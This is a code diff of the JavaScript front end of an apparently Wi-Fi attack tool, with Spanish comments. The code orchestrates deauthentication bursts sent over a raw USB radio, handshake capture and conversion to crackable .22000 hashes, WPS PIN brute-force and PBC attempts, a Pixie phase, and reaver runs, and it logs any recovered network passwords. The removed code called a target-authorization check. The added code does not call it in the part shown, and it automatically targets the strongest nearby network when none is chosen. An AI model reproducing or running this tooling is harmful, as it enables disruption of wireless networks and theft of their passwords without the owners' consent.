-        const st = await window.__invoke('usb_raw_status');
-        if (st.success && st.message && st.message.includes('vivo')) {
-          log('Inyección no soportada por Npcap: intentando deauth USB crudo + captura posterior.', 'warn');
-          // Init radio en canal del objetivo
-          const iniR = await window.__invoke('usb_raw_init', { channel: autoCh9 || 11 });
-          if (iniR && iniR.success) log('Chip USB init OK, canal ' + (autoCh9 || 11) + '.', 'ok');
-          else { log('Chip USB init FALLÓ (canal ' + (autoCh9 || 11) + '): ' + ((iniR && iniR.message) || 'sin respuesta') + '. Se omite el deauth USB.', 'warn'); }
-          // Deauth al objetivo (broadcast por defecto; si hay cliente específico, usar bssid+client)
-          const deauthR = await window.__invoke('usb_raw_deauth', { bssid, channel: autoCh9 || 11, count: 10, target_mac: undefined, reason: 7, delay_ms: 100 });
-          log('[usbraw] ' + deauthR.message, deauthR.success ? 'ok' : 'warn');
-          if (deauthR.success && iniR && iniR.success) {
-            // Dar tiempo al cliente para reconectar (2-5s típico)
-            log('Esperando reconexión del cliente (3s) para capturar handshake…', 'info');
-            await new Promise(r => setTimeout(r, 3000));
-            // Restaurar antenna a managed (Npcap la volverá a ver). usb_raw_restore
-            // SOLO lanza la elevación: NO afirmamos "restaurada" sin verificar.
-            const rr = await window.__invoke('usb_raw_restore', {});
-            log('[usbraw] Restauración a managed lanzada (' + ((rr && rr.message) || '') + '); se verificará con la captura Npcap.', 'info');
-          } else {
-            log('Deauth USB crudo falló; continuando con captura pasiva. Mensaje: ' + deauthR.message, 'warn');
-          }
-        } else {
-          log('Chip USB no disponible o no listo: se omiten pasos RF y se captura pasiva.', 'warn');
-        }
-        // Después del intento USB, continuar con la captura Npcap normal (paso 3/7 del auto-ataque)
-        // que ya está definido más abajo en los steps.push de native_capture
-      }
-    } catch (e) { log('check_injection_capability/usb_raw: ' + e, 'warn'); }
-  }
-
-  window._autoStop = false;
-  showProgress(true);
-  setAttackRunning(true, 'Auto-ataque en curso…');
-  // Cierre honesto: se cuenta qué pasos consiguieron algo real. Si todo se
-  // omitió (sin adaptador, sin captura, sin hash…), el banner final lo dice
-  // en vez de un «COMPLETADO» falso.
-  let autoOk = 0, autoMiss = 0;
-  for (const step of steps) {
-    if (window._autoStop) { log('Auto-ataque cancelado por el usuario.', 'warn'); break; }
-    const btn = document.getElementById('autoAttackBtn');
-    if (btn) btn.textContent = step.n;
-    updateProgress(10 + Math.round(80 * steps.indexOf(step) / steps.length), step.n);
-    log('[' + step.n + ']...', 'warn');
-    currentAttackId = step.bgId || null;
-    let stepOk = false;
-    if (step.run) { try { stepOk = (await step.run()) === true; } catch (e) { log(`[${step.n}] error: ${e}`, 'error'); } }
-    else stepOk = (await invokeAttack(step.cmd, step.args, { ownsLock: true })) === true;
-    if (stepOk) autoOk++; else autoMiss++;
-  }
-  currentAttackId = null;
-  showProgress(false);
-  setAttackRunning(false);
-  window._autoStop = false;
-
-  try {
-    const cleanup = await window.__invoke('cleanup_temp_files', { bssid, keepResults: true });
-    if (cleanup) {
-      log(`Limpieza: ${cleanup.deleted.length} archivos eliminados, ${cleanup.kept.length} conservados.`, 'info');
-      if (cleanup.errors.length) log('Errores limpieza: ' + cleanup.errors.join('; '), 'warn');
-    }
-  } catch (e) {
-    log('Limpieza pos-ataque falló: ' + e, 'warn');
-  }
-
-  log('==============================', autoOk > 0 ? 'ok' : 'warn');
-  if (autoOk > 0) {
-    log(` AUTO-ATTACK COMPLETADO: ${autoOk} paso(s) con resultado, ${autoMiss} omitido(s)/fallido(s)`, 'ok');
-  } else {
-    log(` AUTO-ATTACK SIN RESULTADO: ${autoMiss} paso(s) omitidos o fallidos (revisa los avisos de arriba)`, 'warn');
-  }
-  log('==============================', autoOk > 0 ? 'ok' : 'warn');
-  const btn2 = document.getElementById('autoAttackBtn');
-  if (btn2) btn2.textContent = 'Auto-Ataque';
+  // Motor Linux: el auto-ataque usa el flujo simple (Linux) unificado.
+  log('Auto-ataque (Linux): delegando a simpleAttack…', 'warn');
+  return window.simpleAttack();
 };
 
 
-// Helper: espera a que termine un ataque bg (attack-completed/attack-error) por id.
-// 1.0.107: registro de esperas vivas para que Detener las resuelva al
-// instante (sin esto, una espera sin completion/evento perdido colgaba la
-// orquestación para siempre; el watchdog tampoco limpiaba el flag).
-const _attackWaiters = new Set();
+window.clearSelection = function () {
+  window._selectedBssid = '';
+  window._selectedSsid = '';
+  window._selectedChannel = 0;
+  const b = $('attack-bssid'); if (b) b.value = '';
+  const lab = $('simple-target-label'); if (lab) lab.textContent = 'Objetivo: —';
+  const meta = $('simple-target-meta'); if (meta) meta.textContent = 'Selecciona una red en Escanear (clic en la fila).';
+  const bar = $('scan-attack-bar'); if (bar) bar.style.display = 'none';
+  try { renderRowsKeepSelection && renderRowsKeepSelection(lastNets); } catch (e) {}
+};
+
+window.simpleStop = function () {
+  window._simpleStop = true;
+  window._autoStop = true;
+  try { setAttackRunning(false, 'Detenido por usuario.'); } catch (e) {}
+  try { cancelCurrentAttack && cancelCurrentAttack(); } catch (e) {}
+  log('[ataque] Detención solicitada.', 'warn');
+};
+
+window.simplePwnagotchiKit = async function () {
+  try {
+    const bssid = getSelectedBssid() || '';
+    const ssid = targetSsid() || '';
+    const r = await window.__invoke('gen_pwnagotchi_kit', { bssid, ssid });
+    log('[pwnagotchi] ' + (r?.message || JSON.stringify(r)), r?.success ? 'ok' : 'warn');
+  } catch (e) { log('[pwnagotchi] ' + e, 'error'); }
+};
 window._resolveAttackWaiters = function () {
   const payload = { ok: false, detenido: true };
   for (const f of [..._attackWaiters]) { try { f(payload); } catch (e) {} }
@@ -4853,879 +3980,213 @@ window.syncAttackModeUi = function () {
 document.addEventListener('DOMContentLoaded', () => { try { window.syncAttackModeUi(); } catch {} });
 
 window.simpleAttack = async function () {
-  // Snapshot del modo de ataque al CLIC: no se relee después de esperas de
-  // antena/captura (el usuario eligió el modo antes de pulsar Atacar). En
-  // WPS-only el intento WPS es el ataque y el finally no lanza ni reanuda el
-  // cazador automático (src/attack-policy.js, cont.235).
+  // Snapshot del modo de ataque al CLIC (no releer tras esperas).
   const attackMode = String((($('attack-mode') || {}).value || 'auto')).toLowerCase();
-  // 1.0.106 single-flight: un segundo clic mientras esta instancia aún
-  // espera (medición/captura en curso) NO debe crear un segundo
-  // orquestador que compita por claimAttack al liberarse la antena
-  // (medido 2026-12-11: dos esperas entrelazadas Livebox y TP-Link).
   if (window._simpleOrchestrating) {
-    // 1.0.118: tras cancelar por cambio de objetivo, la orquestación anterior
-    // puede tardar en desenroscar (waiter del plan). Esperar acotado evita el
-    // «Ya hay un ataque en curso» justo después de terminar/cancelar el plan.
     log('El ataque anterior aún está cerrando; se espera (máx 20 s)…', 'warn');
     const t0 = Date.now();
-    while (window._simpleOrchestrating && Date.now() - t0 < 20000) {
-      await new Promise((r) => setTimeout(r, 250));
+    while (window._simpleOrchestrating && (Date.now() - t0) < 20000) {
+      await new Promise(r => setTimeout(r, 500));
     }
     if (window._simpleOrchestrating) {
       log('⚠️ Ya hay un ataque en curso; deténlo antes de lanzar otro.', 'warn');
       return;
     }
-    log('Orquestación anterior liberada; sigue el ataque.', 'info');
   }
   window._simpleOrchestrating = true;
-  const clearOrch = () => { window._simpleOrchestrating = false; };
-  // Snapshot del objetivo AL CLIC (1.0.106): las esperas siguientes pueden
-  // durar >1 min y un rescan intermedio puede vaciar campos/lista; la
-  // resolución posterior rellena solo huecos desde aquí, nunca pisa una
-  // selección nueva intacta.
-  const snapBssidRaw = String(valOrEmpty(($('attack-bssid') || {}).value) || valOrEmpty($('ultra-bssid')?.value) || '').trim();
-  const snapNet = snapBssidRaw
-    ? (lastNets || []).find(x => String(x.bssid || '').toUpperCase() === snapBssidRaw.toUpperCase())
-    : null;
-  const entrySnap = {
-    bssid: snapBssidRaw,
-    // 1.0.107: el SSID del snapshot debe pertenecer a ESTE BSSID (red del
-    // scan primero; ultra-ssid solo si ultra-bssid coincide con el snapshot).
-    ssid: (snapNet && snapNet.ssid && !/oculta/i.test(snapNet.ssid) ? snapNet.ssid : '')
-      || (snapBssidRaw && String(valOrEmpty($('ultra-bssid')?.value)).toUpperCase() === snapBssidRaw.toUpperCase() ? valOrEmpty($('ultra-ssid')?.value) : '')
-      || (window._profile && window._profile.ssid && snapBssidRaw && String(window._profile.bssid || '').toUpperCase() === snapBssidRaw.toUpperCase() ? window._profile.ssid : ''),
-    channel: parseInt(snapNet && snapNet.channel, 10) || parseInt(selectedChannel(), 10) || 0,
-  };
-  // B3: un ataque manual rearma el crack delegado aunque antes se pulsara
-  // «Detener» (ese flag frena al cazador, no al botón Atacar).
-  window._aicCancelRequested = false;
-  // Cont. 111 (log 20:49:54): un Atacar NUEVO también rearma `_simpleStop`.
-  // Sin esto, el flag que dejó un Detener anterior hacía salir al instante
-  // de los bucles de espera de abajo («Ataque detenido por el usuario durante
-  // la espera») aunque acabaras de pulsar Atacar contra otra red; lo
-  // reseteaba recién en la línea del try, después de esas esperas. Si el
-  // usuario pulsa Detener DURANTE la espera, el flag vuelve a ponerse y la
-  // espera aborta igual.
   window._simpleStop = false;
-  window._autoStop = false;
-  // La medición automática pendiente no se cancela aquí: su timer se
-  // pospone solo mientras haya un ataque en curso (cont. 76).
-  // NOTA: aquí había `if (!activeNet && ...)` con `activeNet` SIN DECLARAR en
-  // todo el repo → ReferenceError en la 1ª línea → el clic no hacía nada y el
-  // error ni caía en el try/catch. La validación real (objetivo O material
-  // .22000/.pcap) está más abajo, dentro del try; ese chequeo era además
-  // redundante y bloqueaba el flujo Pwnagotchi sin red seleccionada.
-  if (attackIsBusy()) {
-    try {
-      const r = await window.__invoke('list_attack_processes');
-      const out = (r?.output || '') + ' ' + (r?.stderr || '');
-      let vivos;
-        try { const j = JSON.parse(out.trim()); const arr = Array.isArray(j) ? j : (j.processes || j.attacks || j.running || null); vivos = Array.isArray(arr) ? arr.length > 0 : (typeof j.count === 'number' ? j.count > 0 : null); } catch (e) { vivos = null; }
-        if (vivos === null) vivos = /PID|\d{3,}/.test(out) && !/no hay|none|0 procesos|no running/i.test(out);
-      if (!vivos) {
-        log('Lock de ataque liberado automaticamente (no quedan procesos vivos).', 'info');
-        setAttackRunning(false);
-        currentAttackId = null;
+  if (!claimAttack('simple_attack')) { window._simpleOrchestrating = false; return false; }
+  setAttackRunning(true, 'Ataque Linux en curso…');
+  // Declaradas antes del try para que el finally nunca lance ReferenceError.
+  let bssid = String(getSelectedBssid() || '').trim();
+  let ssid = String(targetSsid() || '').trim();
+  let ch = Number(selectedChannel() || 0) || 0;
+  try { if (window.maybeStartAutoHunt) window.maybeStartAutoHunt(bssid, ssid, ch); } catch (e) {}
+  const providedHash = valOrEmpty(($('ultra-hash') || {}).value || '');
+  const providedPcap = valOrEmpty(($('convert-native-pcap') || {}).value || '');
+  try { // Material provisto
+    // Resolver objetivo si falta
+    if (!bssid) {
+      const nets = Array.isArray(lastNets) ? lastNets : [];
+      const best = nets.slice().sort((a,b)=>(b.signal||-999)-(a.signal||-999))[0];
+      if (best) { bssid = best.bssid; ssid = best.ssid || ssid; ch = best.channel || ch; window.selectNetwork && window.selectNetwork(best.bssid, best.ssid, best.signal, best.channel, best.security); }
+    }
+    if (!bssid) { log('Selecciona una red objetivo en Escanear antes de atacar.', 'warn'); return; }
+    if (!ch) {
+      const n = (lastNets||[]).find(x => String(x.bssid||'').toUpperCase()===String(bssid).toUpperCase());
+      if (n && n.channel) ch = Number(n.channel)||0;
+    }
+
+    // Material aportado manualmente (hash/pcap) => saltar captura.
+    if (providedHash) {
+      log('[ataque] Usando hash provisto: ' + providedHash, 'info');
+      window._ultraHashPath = providedHash;
+      markMaterialOrigin(providedHash, bssid, ssid);
+    }
+    if (!providedHash && providedPcap) {
+      log('[ataque] Convirtiendo pcap provisto a .22000…', 'info');
+      const conv = await window.__invoke('pcap_to_22000', { pcapPath: providedPcap, outPath: null, ssid: ssid || null, bssid });
+      if (conv && conv.output_file && Number(conv.hashes||0) > 0) {
+        window._ultraHashPath = conv.output_file;
+        markMaterialOrigin(conv.output_file, bssid, ssid);
+        log('[ataque] Hash listo: ' + conv.output_file + ' (' + conv.hashes + ' hashes)', 'ok');
       } else {
-        log('Ya hay un ataque en curso. Pulsa Detener si quieres cancelarlo.', 'warn');
-        clearOrch();
-        return;
+        log('[ataque] La conversión no produjo hashes: ' + (conv?.message || 'sin detalle'), 'warn');
       }
-    } catch (e) {
-      log('Error verificando procesos: ' + e, 'error');
-      clearOrch();
-      return;
     }
-  }
-  // No lanzar pipeline manual mientras hay una captura AIC en curso: un solo
-  // rebind WinUSB + `aic_lock`; si se pulsa Detener, el `aic_fw` ya lanzado no
-  // se cancela desde JS sin protocolo backend y `_aicBusy` no se limpia a mano.
-  // EXCEPCIÓN (auto-medición de clientes/WPS tras escanear): Atacar la
-  // precancela y espera a que la sesión pasiva termine sola (la captura AIC
-  // en curso no se puede matar desde JS; al terminar restaura el vendor y
-  // aquí seguimos). Antes esto rechazaba el ataque al instante (cont. 70).
-  if (window._aicBusy && window._autoMeasuring) {
-    log('[auto] medición automática de clientes/WPS en curso: se cancela para atacar ya (la sesión pasiva en curso no se puede cortar; se espera a que termine y restaure la antena)…', 'warn');
-    try { window.stopClientsScan(); } catch (e) { /* ya hay log en stopClientsScan */ }
-    const waitStart = Date.now();
-    let lastBeat = 0;
-    while (window._aicBusy && !window._simpleStop && Date.now() - waitStart < 120000) {
-      if (Date.now() - lastBeat >= 10000) {
-        lastBeat = Date.now();
-        log('[auto] esperando a que termine la medición cancelada… ' + Math.round((Date.now() - waitStart) / 1000) + ' s', 'info');
-      }
-      await new Promise((r) => setTimeout(r, 500));
-    }
-    if (window._simpleStop) {
-      log('Ataque detenido por el usuario durante la espera.', 'warn');
-      clearOrch();
-      return;
-    }
-    if (window._aicBusy) {
-      log('La medición automática no se liberó en 120 s; pulsa Detener y reintenta el ataque.', 'error');
-      clearOrch();
-      return;
-    }
-    log('[auto] antena liberada; sigue el ataque.', 'ok');
-  } else if (window._aicBusy) {
-    // Cualquier otra captura AIC en curso (cazador u otro panel): se pausa el
-    // cazador si lo hay y se espera a que la captura en vuelo termine sola
-    // (no se puede matar desde JS; al acabar restaura el vendor), en vez de
-    // rebotar al instante. Antes: return inmediato (cont. 75/77).
-    log('[auto] captura AIC en curso: se espera a que termine para atacar (máx 150 s)…', 'warn');
-    try { pauseHunterForAttack(); } catch (e) { /* el guard de abajo sigue mandando */ }
-    const waitStart = Date.now();
-    let lastBeat = 0;
-    while (window._aicBusy && !window._simpleStop && Date.now() - waitStart < 150000) {
-      if (Date.now() - lastBeat >= 10000) {
-        lastBeat = Date.now();
-        log('[auto] esperando a que termine la captura AIC… ' + Math.round((Date.now() - waitStart) / 1000) + ' s', 'info');
-      }
-      await new Promise((r) => setTimeout(r, 500));
-    }
-    if (window._simpleStop) {
-      log('Ataque detenido por el usuario durante la espera.', 'warn');
-      clearOrch();
-      return;
-    }
-    if (window._aicBusy) {
-      log('La captura AIC en curso no terminó en 150 s; pulsa Detener y reintenta el ataque.', 'error');
-      clearOrch();
-      return;
-    }
-    log('[auto] antena liberada; sigue el ataque.', 'ok');
-  }
 
-  try { pauseHunterForAttack(); } catch (e) { /* 1.0.107: un fallo aquí no debe dejar _simpleOrchestrating pegado */ }
-  // E0-20 fase 1 + D-19: registro de objetivo (sin avisos) + gate PMF antes de TX.
-  // El registro definitivo ocurre tras resolver `bssid`, no con clic en red.
-
-  if (!claimAttack('simple_attack')) {
-    // F4 cont.88: pauseHunterForAttack ya pudo pausar el cazador; no dejar
-    // `_hunterPaused` colgado si no llegamos al `try/finally`.
-    try { resumeHunterIfPaused(); } catch (e) { /* reanudación best-effort */ }
-    clearOrch();
-    return;
-  }
-  window._simpleOrchestrating = true;
-  setAttackRunning(true, 'Preparando ataque…');
-  window._simpleStop = false;
-  window._autoStop = false;
-  showProgress(true);
-  updateProgress(2, 'Iniciando…');
-  _liveBuf = '';
-  const lcv = $('live-cv'); if (lcv) lcv.textContent = '─ Logs en tiempo real (stdout/stderr) ─';
-  const stageEl = $('simple-stage');
-  const setStage = (t, pct) => {
-    if (stageEl) stageEl.textContent = t || '';
-    if (pct != null) updateProgress(pct, t || '');
-    if (t) log(`[etapa] ${t}`, 'info');
-  };
-
-  // Declaradas FUERA del try: el bloque finally necesita bssid/ssid/ch para
-  // addAttackResult. Dentro del try eran `let` de ámbito de bloque y el
-  // finally las leía → ReferenceError al terminar CADA ataque (arnés detectado).
-  let cracked = false;
-  let aicCrackTimedOut = false; // 1.0.107: auto-crack AIC cortado por timeout
-  let aicCrackAttempted = false; // 1.0.108: el auto-crack AIC ya ejecutó el plan en este ataque
-  let hashFile = null;
-  let natGuid = null;
-  let natPcap = null;
-  let bssid = '';
-  let ssid = '';
-  let ch = undefined;
-
-  try {
-    // Material provisto (flujo Pwnagotchi/externo): .22000 o .pcap/.pcapng
-    let providedHash = '';
-    let providedPcap = '';
-    const pickMat = (v) => {
-      if (!v) return;
-      const s = String(v).trim();
-      if (/\.22000$/i.test(s)) { if (!providedHash) providedHash = s; }
-      else if (/\.pcapng?$/i.test(s)) { if (!providedPcap) providedPcap = s; }
-    };
-    pickMat(valOrEmpty($('ultra-hash')?.value));
-    pickMat(valOrEmpty($('crack-hash')?.value));
-    pickMat(valOrEmpty($('crackx-hash')?.value));
-    pickMat(valOrEmpty($('convert-native-pcap')?.value));
-    const externalGenerator = valOrEmpty($('ultra-external')?.value) || null;
-    const hasMaterial = !!(providedHash || providedPcap);
-
-    // 0) Objetivo (best effort)
-    bssid = ($('attack-bssid')?.value || '').trim() || valOrEmpty($('ultra-bssid')?.value) || '';
-    // 1.0.106: si una espera larga + rescan intermedio vació los campos,
-    // rescatar el BSSID del clic (solo hueco vacío; selección intacta manda).
-    if (!bssid && entrySnap.bssid) {
-      bssid = entrySnap.bssid;
-      log('[auto] objetivo rescatado del clic (los campos se vaciaron durante la espera): ' + bssid, 'info');
-    }
-    if (!bssid && !hasMaterial) {
-      setStage('Escaneando redes…', 5);
-      try { await window.doScan(); } catch (e) { log('Scan falló: ' + e, 'error'); }
-      bssid = autoSelectStrongest() || (($('attack-bssid')?.value || '').trim());
-    }
-    if (!bssid && !hasMaterial) {
-      log('Sin objetivo y sin material (.22000/.pcap). Selecciona una red en Escanear o indica un hash/captura (p.ej. traída de Pwnagotchi) y pulsa Atacar.', 'error');
-      return;
-    }
-    if (window._simpleStop) throw new Error('cancelado');
-
-    if (bssid) {
-      const n = lastNets.find(x => (x.bssid || '').toUpperCase() === bssid.toUpperCase()) || {};
-      ssid = valOrEmpty($('ultra-ssid')?.value) || (n.ssid && !/oculta/i.test(n.ssid) ? n.ssid : '') || (window._profile && window._profile.ssid) || '';
-      ch = parseInt(n.channel) || selectedChannel() || undefined;
-      // 1.0.106: huecos de SSID/canal desde el snapshot del clic (misma red).
-      if (entrySnap.bssid && entrySnap.bssid.toUpperCase() === bssid.toUpperCase()) {
-        if (!ssid && entrySnap.ssid) ssid = entrySnap.ssid;
-        if (!ch && entrySnap.channel) ch = entrySnap.channel;
-      }
-      log(`Objetivo: ${ssid || '(oculta/desconocido)'} · ${bssid} · CH ${ch || '?'} · ${n.security || ''}`, 'ok');
-      if (!(await window.ensureAttackTargetAuthorized({ bssid, ssid, channel: ch, source: 'simpleAttack' }))) {
-        window._simpleStop = true; // impide que `finally` arranque auto-caza
-        return;
-      }
-      if (!(await window.checkPmfGate(bssid, ch))) { window._simpleStop = true; return; }
-      syncTargetEverywhere(bssid, ssid, ch);
-
-      // Modo de ataque: auto / wps / handshake (snapshot en el clic, ver arriba).
-      // Auto solo lanza WPS si la detección pasiva lo confirma activo, no está
-      // bloqueado y sus ConfigMethods anuncian PIN o PBC (o no se midieron).
-      // Un IE con métodos 0x0000 (medido en MOVISTAR_2E00) no corresponde a
-      // un ataque WPS: se sigue con el handshake.
-      const wd = (typeof wpsDetail === 'function') ? wpsDetail(n) : { hasPin: false, hasPbc: false };
-      const wpsMethodsKnown = !!(n && typeof n.wps_config_methods === 'number');
-      const wpsUsable = !wpsMethodsKnown || wd.hasPin || wd.hasPbc;
-      const wpsActive = !!(n && n.wps_known === true && !n.wps_locked && wpsUsable);
-      const wpsLocked = !!(n && n.wps_known === true && n.wps_locked);
-      const wpsNoMethod = !!(n && n.wps_known === true && !n.wps_locked && !wpsUsable);
-      const wpsUnknown = n && !n.wps_known && !n.wps_seen;
-      const wantWps = attackMode === 'wps' || (attackMode === 'auto' && wpsActive);
-      const wantHandshake = attackMode === 'handshake' || attackMode === 'auto';
-
-      if (attackMode === 'handshake') {
-        log('[modo] Solo handshake: se omite WPS.', 'info');
-      } else if (attackMode === 'auto' && wpsLocked) {
-        log('[WPS] AP con WPS bloqueado (LOCKED): no corresponde lanzar WPS; se sigue con handshake.', 'info');
-      } else if (attackMode === 'auto' && wpsNoMethod) {
-        log('[WPS] AP anuncia WPS sin métodos utilizables (ConfigMethods 0x0000, sin PIN ni PBC): no corresponde lanzar WPS; se sigue con handshake.', 'info');
-      } else if (bssid && ssid && ch && wpsUnknown && attackMode === 'auto') {
-        log('[WPS] WPS no medido en este objetivo (columna «–»). Pulsa «Comprobar WPS»/captura pasiva para detectarlo; en Auto se intentará handshake.', 'info');
-      }
-
-      if (bssid && ssid && ch && wantWps) {
-        const freqMhz = window.channelToFreqMhz(ch) || 2437;
-        const pbcOnly = wpsMethodsKnown && !wd.hasPin && wd.hasPbc;
-        const wpsCfg = (window._appConfig && window._appConfig.wps) || {};
-        // PBC primero: si el usuario pulsó el botón del AP, la ventana PBC es la
-        // más probable. Se prueba si PBC está anunciado (o no se midió), salvo
-        // que la config lo desactive (`wps.pbcFirst`).
-        const pbcFirst = wpsCfg.pbcFirst !== false;
-        const canPbc = wd.hasPbc || !wpsMethodsKnown;
-        const wantsPinLoop = wpsMethodsKnown ? wd.hasPin : true;
-        if (!wpsActive) {
-          log(`[WPS] Modo solo WPS: lanzando ataque WPS nativo aunque WPS no esté confirmado (${wpsUnknown ? 'no medido' : (n && n.wps_known ? (wpsLocked ? 'bloqueado' : 'sin métodos PIN/PBC') : 'sin datos')}).`, 'warn');
-        } else if (pbcOnly) {
-          log('[WPS] Objetivo con WPS solo PBC (sin métodos PIN): lanzando intento PBC nativo…', 'warn');
-        } else if (pbcFirst && canPbc) {
-          log(`[WPS] Objetivo con WPS activo (config_methods=${n.wps_config_methods ?? '?'}) → intento PBC primero (ventana del botón) y, si falla, bucle PIN…`, 'warn');
-        } else if (wpsActive) {
-          log(`[WPS] Objetivo con WPS activo (config_methods=${n.wps_config_methods ?? '?'}, state=${n.wps_state ?? '?'}${wpsMethodsKnown ? '' : ', métodos no medidos'}) → lanzando bucle PIN nativo AIC (mitades, P1/P2=0)…`, 'warn');
-        }
-        let wpsRes = null;
-        let pbcTried = false;
-        let bindingState = 'unknown';
+    // Fase WPS (Linux/reaver) si procede
+    const wpsMode = attackMode === 'wps';
+    const autoMode = attackMode === 'auto';
+    let wpsDone = false;
+    if ((wpsMode || autoMode) && !window._simpleStop) {
+      const wpsKnown = typeof wpsIsKnownActive === 'function' ? wpsIsKnownActive(bssid) : false;
+      const wpsLocked = typeof wpsIsLocked === 'function' ? wpsIsLocked(bssid) : false;
+      const canTryWps = wpsMode || (wpsKnown && !wpsLocked);
+      if (canTryWps) {
+        log(`[WPS] (Linux) reaver contra ${ssid||bssid} CH${ch||'?'}…`, 'warn');
+        updateProgress && updateProgress(10, 'WPS Linux (reaver)…');
         try {
-          bindingState = await window.__invoke('wps_aic_binding_state').catch(() => 'unknown');
-        } catch (e) {
-          bindingState = 'unknown';
-        }
-        const canNativeWps = bindingState !== 'usbip';
-        if (bindingState === 'usbip') {
-          log('[WPS] AIC no vendor/WinUSB (USBIP/VBoxUSB); salto el ataque nativo y uso Linux reaver (RT73 2,4/AIC 5 GHz).', 'info');
-        }
-        try {
-          // 1) PBC primero (o único PBC): barato y captura la ventana del botón.
-          if (canNativeWps && (pbcOnly || (pbcFirst && canPbc)) && !window._simpleStop) {
-            pbcTried = true;
-            const pr = await window.__invoke('aic_wps_probe', { bssid, freq: freqMhz, ssid, pin: 'pbc' });
-            const pbcWon = !!(pr && (pr.success || pr.pin_first_half_ok || (pr.credential && pr.credential.psk)));
-            if (pbcWon || pbcOnly) wpsRes = pr;
-            if (pbcWon) log('[WPS] PBC: ' + ((pr && pr.message) || 'resultado'), 'ok');
-            else if (!pbcOnly) log('[WPS] PBC sin PIN/PSK: ' + ((pr && pr.message) || 'sin respuesta'), 'info');
-          }
-          // 2) Bucle PIN (si hay métodos PIN o no se midieron) cuando PBC no lo resolvió.
-          if (canNativeWps && !wpsRes && wantsPinLoop && !window._simpleStop) {
-            wpsRes = await window.__invoke('aic_wps_pin_loop', { bssid, freq: freqMhz, ssid, startP1: 0, startP2: 0 });
-          }
-          const r = wpsRes;
-          if (!r) {
-            log(pbcTried
-              ? '[WPS] PBC intentado sin éxito y el AP no anuncia métodos PIN: no hay más que probar por WPS.'
-              : '[WPS] Sin métodos WPS utilizables (ni PIN ni PBC): no se lanza el ataque WPS.', 'info');
-          } else if (r && r.success && r.credential && r.credential.psk) {
-            const pin = r.pin ? ` PIN ${r.pin}` : '';
-            log(`✅ WPS NATIVO: PSK recuperada de M8${pin}: ${r.credential.psk}`, 'ok');
-            cracked = true;
-            hashFile = null; // WPS nativo no produce .22000; la PSK ya está en r.credential.psk
-            window.flowResult && window.flowResult(`✅ WPS: PSK recuperada (M8) para ${ssid || bssid}${pin}: ${r.credential.psk}`);
-            renderHero();
-            return; // éxito real
-          } else if (r && r.pin) {
-            // PIN confirmado por el AP (M4+M6) aunque M8/PSK no haya llegado.
-            log(`🔑 PIN correcto: ${r.pin} (M4+M6 aceptados). ${r.success ? 'PSK: ' + r.credential.psk : 'M8/PSK no disponible; con este PIN puedes enrollar tu equipo por WPS (no es la clave Wi-Fi).'}`, r.success ? 'ok' : 'warn');
-            if (attackMode === 'wps') {
-              window.flowResult && window.flowResult(`🔑 WPS: PIN correcto ${r.pin}. ${r.success ? `PSK: ${r.credential.psk}` : 'M8/PSK no disponible; con este PIN puedes enrollar tu equipo por WPS (no es la clave Wi-Fi).'} Modo solo WPS: no se lanza el cazador automático.`);
-              renderHero();
-              return; // Solo WPS: el PIN es el objetivo; no handshake ni cazador
-            }
-            // Auto: el PIN queda registrado; se continúa con el flujo normal.
-          } else if (r && r.cancelled) {
-            log('⏹ Bucle WPS cancelado por el usuario.', 'warn');
-          } else {
-            const wm = (r && r.message) || ((r && r.associated)
-              ? 'WPS terminó sin PSK real.'
-              : 'Asociación 802.11 NO completada: sin enlace no hay bucle PIN.');
-            log((/^[⚠️❌]/.test(wm) ? wm : '⚠️ ' + wm), 'warn');
-          }
-        } catch (e) {
-          log('[WPS] Error invocando el flujo WPS nativo: ' + e, 'error');
-        }
-        if (window._simpleStop) throw new Error('cancelado');
-        // Fase Pixie automática (modo registrador + búsqueda de semilla PRNG).
-        // Solo si el AP puede actuar como enrollee, no se canceló y no hay PIN
-        // ya recuperado. Config `wps.pixieAuto` (default on).
-        let pixieRes = null;
-        const pixieOn = wpsCfg.pixieAuto !== false;
-        const wpsHadPin = !!(wpsRes && wpsRes.pin);
-        const wpsCancelled = !!(wpsRes && wpsRes.cancelled);
-        if (canNativeWps && !window._simpleStop && !wpsHadPin && !wpsCancelled && pixieOn) {
-          const stopBtn = $('aic-wps-stop');
-          window._aicWpsLoopBusy = true;
-          if (stopBtn) stopBtn.disabled = false;
-          try {
-            log('[WPS] Fase Pixie: modo registrador (búsqueda de semilla PRNG)…', 'info');
-            pixieRes = await window.__invoke('aic_wps_registrar_probe', { bssid, freq: freqMhz, ssid, pin: '' });
-            if (pixieRes && pixieRes.success) {
-              log('[WPS] Pixie recuperó el PIN: ' + pixieRes.message, 'ok');
-            } else {
-              log('[WPS] Pixie sin PIN: ' + ((pixieRes && pixieRes.message) || 'sin respuesta del AP'), 'info');
-            }
-          } catch (e) {
-            log('[WPS] Fase Pixie: ' + e, 'warn');
-          } finally {
-            window._aicWpsLoopBusy = false;
-            if (stopBtn) stopBtn.disabled = true;
-          }
-        }
-        if (attackMode === 'wps') {
-          const why = wpsRes && !wpsRes.associated
-            ? 'asociación 802.11 no completada'
-            : wpsRes && /M2D/i.test(String(wpsRes.message || ''))
-              ? 'el AP respondió M2D (no concede PIN en este momento)'
-              : 'sin PSK real';
-          const pix = pixieRes && pixieRes.success ? ' Pixie: ' + pixieRes.message : '';
-          window.flowResult && window.flowResult(`WPS: sin PSK real — ${why}.${pix} Modo solo WPS: no se lanza el cazador automático.`);
-          renderHero();
-          return; // Solo WPS: no continuar con handshake ni cazador automático
-        }
-        if (pixieRes && pixieRes.success) {
-          window.flowResult && window.flowResult('🔑 WPS Pixie: ' + pixieRes.message + ' Se continúa con el handshake.');
-        }
-        // Fase Linux automática: reaver en WSL2 eligiendo RT73 en 2,4/AIC en 5 GHz
-        // (el AIC 2,4 canal está limitado en este build WSL). Config
-        // `linux.autoReaver` y `linux.reaverSeconds`.
-        const linuxCfg = (window._appConfig && window._appConfig.linux) || {};
-        if (!window._simpleStop && !wpsHadPin && !wpsCancelled && linuxCfg.autoReaver !== false && ch && ch <= 14) {
-          const lsecs = linuxCfg.reaverSeconds || 90;
-          const stopBtn = $('aic-wps-stop');
-          window._aicWpsLoopBusy = true;
-          if (stopBtn) stopBtn.disabled = false;
-          try {
-            log('[linux] Fase Linux automática: reaver (Pixie) en WSL2, ' + lsecs + ' s (2,4→RT73)…', 'info');
-            const lr = await window.__invoke('linux_reaver_auto', { bssid, channel: ch, pin: null, pixie: true, seconds: lsecs });
-            if (lr && lr.psk) {
-              log('✅ Linux reaver: PSK ' + lr.psk, 'ok');
-              cracked = true;
-              hashFile = null;
